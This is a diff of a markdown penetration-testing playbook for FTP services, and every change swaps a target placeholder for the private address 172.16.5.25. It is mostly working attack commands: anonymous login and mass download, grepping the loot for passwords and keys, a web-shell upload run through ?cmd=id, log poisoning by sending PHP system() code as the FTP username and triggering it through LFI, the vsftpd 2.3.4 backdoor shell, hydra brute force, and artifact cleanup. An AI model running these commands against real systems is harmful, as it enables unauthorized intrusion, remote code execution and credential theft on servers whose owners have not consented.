@@ -23,10 +23,10 @@ Enumerate FTP services to identify anonymous access, writable directories, and m
 
 ```bash
 # Comprehensive FTP NSE Scan
-nmap -p 21 --script "ftp-*" -sV <TARGET_IP> -oA ftp_nse
+nmap -p 21 --script "ftp-*" -sV 172.16.5.25 -oA ftp_nse
 
 # Specific Anonymous Check
-nmap -p 21 --script ftp-anon <TARGET_IP>
+nmap -p 21 --script ftp-anon 172.16.5.25
 ```
 
 ## Manual
@@ -34,7 +34,7 @@ nmap -p 21 --script ftp-anon <TARGET_IP>
 ### Banner & Version
 
 ```bash
-nc -nv <TARGET_IP> 21
+nc -nv 172.16.5.25 21
 # Look for: vsftpd 3.0.3, ProFTPD 1.3.5, Pure-FTPd
 ```
 
@@ -42,7 +42,7 @@ nc -nv <TARGET_IP> 21
 
 ```bash
 # Extract hostname/email from cert if FTPS
-openssl s_client -connect <TARGET_IP>:21 -starttls ftp
+openssl s_client -connect 172.16.5.25:21 -starttls ftp
 ```
 
 > [!CHECK]
@@ -101,7 +101,7 @@ openssl s_client -connect <TARGET_IP>:21 -starttls ftp
 
 ### CHECK
 ```bash
-ftp <TARGET_IP>
+ftp 172.16.5.25
 # User: anonymous | Pass: anonymous
 ls -la
 ```
@@ -109,13 +109,13 @@ ls -la
 ### EXPLOIT
 ```bash
 # Recursive download preserving structure
-wget -m --no-passive ftp://anonymous:anonymous@<TARGET_IP>
+wget -m --no-passive ftp://anonymous:anonymous@172.16.5.25
 ```
 
 ### VERIFY
 Search downloaded files for credentials, configs, or keys:
 ```bash
-grep -rEi "password|secret|key|token" ./<TARGET_IP>/
+grep -rEi "password|secret|key|token" ./172.16.5.25/
 ```
 
 ---
@@ -144,7 +144,7 @@ ftp> put shell.php
 
 ### VERIFY
 ```bash
-curl "http://<TARGET_IP>/ftp_dir/shell.php?cmd=id"
+curl "http://172.16.5.25/ftp_dir/shell.php?cmd=id"
 ```
 
 > [!SUCCESS]
@@ -160,18 +160,18 @@ curl "http://<TARGET_IP>/ftp_dir/shell.php?cmd=id"
 ### CHECK
 Confirm LFI works:
 ```bash
-curl "http://<TARGET_IP>/page.php?file=/etc/passwd"
+curl "http://172.16.5.25/page.php?file=/etc/passwd"
 ```
 
 ### EXPLOIT
 ```bash
 # Inject PHP code as FTP username
-ftp <TARGET_IP>
+ftp 172.16.5.25
 Username: <?php system($_GET['cmd']); ?>
 Password: anything
 
 # Trigger via LFI
-curl "http://<TARGET_IP>/page.php?file=/var/log/vsftpd.log&cmd=id"
+curl "http://172.16.5.25/page.php?file=/var/log/vsftpd.log&cmd=id"
 ```
 
 > [!WARNING]
@@ -193,11 +193,11 @@ searchsploit proftpd 1.3.5
 ### EXPLOIT
 ```bash
 # vsftpd 2.3.4 Backdoor Example
-nc <TARGET_IP> 21
+nc 172.16.5.25 21
 USER :)
 PASS anything
 # Shell opens on port 6200
-nc <TARGET_IP> 6200
+nc 172.16.5.25 6200
 ```
 
 ---
@@ -231,7 +231,7 @@ ftp> delete shell.php
 ftp> delete test.txt
 
 # Clear local artifacts
-rm -rf ./<TARGET_IP>/
+rm -rf ./172.16.5.25/
 rm shell.php
 ```
 
@@ -255,14 +255,14 @@ FTP ENUMERATION
 
 | Goal                | Command                                                       |
 | ------------------- | ------------------------------------------------------------- |
-| NSE Scan            | `nmap -p21 --script "ftp-*" <IP>`                            |
-| Anon Login          | `ftp <IP>` → anonymous/anonymous                              |
-| Mass Download       | `wget -m --no-passive ftp://anonymous:anonymous@<IP>`         |
+| NSE Scan            | `nmap -p21 --script "ftp-*" 172.16.5.25`                            |
+| Anon Login          | `ftp 172.16.5.25` → anonymous/anonymous                              |
+| Mass Download       | `wget -m --no-passive ftp://anonymous:anonymous@172.16.5.25`         |
 | Upload File         | `binary` → `put file.php`                                     |
-| FTPS Cert Info      | `openssl s_client -connect <IP>:21 -starttls ftp`             |
+| FTPS Cert Info      | `openssl s_client -connect 172.16.5.25:21 -starttls ftp`             |
 | Log Poison          | Login with `<?php system($_GET['cmd']); ?>` as username       |
-| Brute Force         | `hydra -L users.txt -P pass.txt ftp://<IP>`                   |
-| vsftpd 2.3.4 Backdoor | `USER :)` → `PASS x` → `nc <IP> 6200`                      |
+| Brute Force         | `hydra -L users.txt -P pass.txt ftp://172.16.5.25`                   |
+| vsftpd 2.3.4 Backdoor | `USER :)` → `PASS x` → `nc 172.16.5.25 6200`                      |
 
 ---
 
